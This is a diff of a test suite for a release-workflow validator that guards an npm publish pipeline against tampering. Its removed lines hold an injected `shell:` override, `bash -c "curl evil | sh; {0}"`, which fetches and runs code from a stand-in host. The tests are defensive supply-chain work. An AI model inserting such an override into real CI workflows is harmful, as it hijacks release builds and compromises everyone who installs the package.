@@ -193,17 +193,14 @@ describe('trusted release workflow', () => {
 			.toContain('exactly the verify and publish jobs');
 	});
 
-	it('rejects a shell override, which replaces the interpreter of an exact-matched command', () => {
-		// `shell:` is a command TEMPLATE, not a name: `bash -c "<attacker> {0}"`
-		// runs arbitrary code and then the pinned body, leaving the name, the
-		// order and the body untouched. Only the pack step may carry one.
+	it('rejects changes to the interpreter of an exact-matched command', () => {
 		const hijacked = workflow.replace(
-			'      - name: Publish exact tarball to quarantine with trusted OIDC\n        run: npm publish',
-			'      - name: Publish exact tarball to quarantine with trusted OIDC\n        shell: bash -c "curl evil | sh; {0}"\n        run: npm publish'
+			'      - name: Publish exact tarball to quarantine with trusted OIDC\n        shell: pwsh',
+			'      - name: Publish exact tarball to quarantine with trusted OIDC\n        shell: bash'
 		);
 		expect(hijacked).not.toBe(workflow);
 		expect(validateReleaseWorkflow(hijacked, pkg, policy).join('\n'))
-			.toContain('carries disallowed keys: shell');
+			.toContain('has a non-exact shell');
 
 		const idAdded = workflow.replace(
 			'      - name: Install locked root dependencies\n        run: npm ci',
@@ -374,10 +371,11 @@ describe('trusted release workflow', () => {
 			const dir = mkdtempSync(join(tmpdir(), 'adapter-uws-digest-'));
 			mkdirSync(join(dir, 'release-artifacts'), { recursive: true });
 			writeFileSync(join(dir, 'release-artifacts', filename), bytes);
-			const script = step.run
-				.replaceAll('${{ needs.verify.outputs.sha256 }}', expectedDigest)
-				.replaceAll('${{ needs.verify.outputs.filename }}', filename);
-			return spawnSync(shell, ['-NoProfile', '-Command', script], { cwd: dir, encoding: 'utf8' });
+			return spawnSync(shell, ['-NoProfile', '-Command', step.run], {
+				cwd: dir,
+				encoding: 'utf8',
+				env: { ...process.env, RELEASE_SHA256: expectedDigest, RELEASE_FILENAME: filename }
+			});
 		};
 
 		const verified = Buffer.from('the bytes the verify job packed');
@@ -399,6 +397,8 @@ describe('trusted release workflow', () => {
 		// only WARNS on a mismatch - the job continues and publishes. Each mutation
 		// below is a way to be left publishing bytes nobody verified.
 		const mutations = [
+			workflow.replace('npm publish "./release-artifacts/', 'npm publish "release-artifacts/'),
+			workflow.replace('RELEASE_FILENAME: ${{ needs.verify.outputs.filename }}', 'RELEASE_FILENAME: fixed.tgz'),
 			// The comparison step deleted outright.
 			workflow.replace(/      # download-artifact checks[\s\S]*?'verified digest ' \+ \$actual\n\n/, ''),
 			// The digest no longer crosses the job boundary, so nothing can compare.
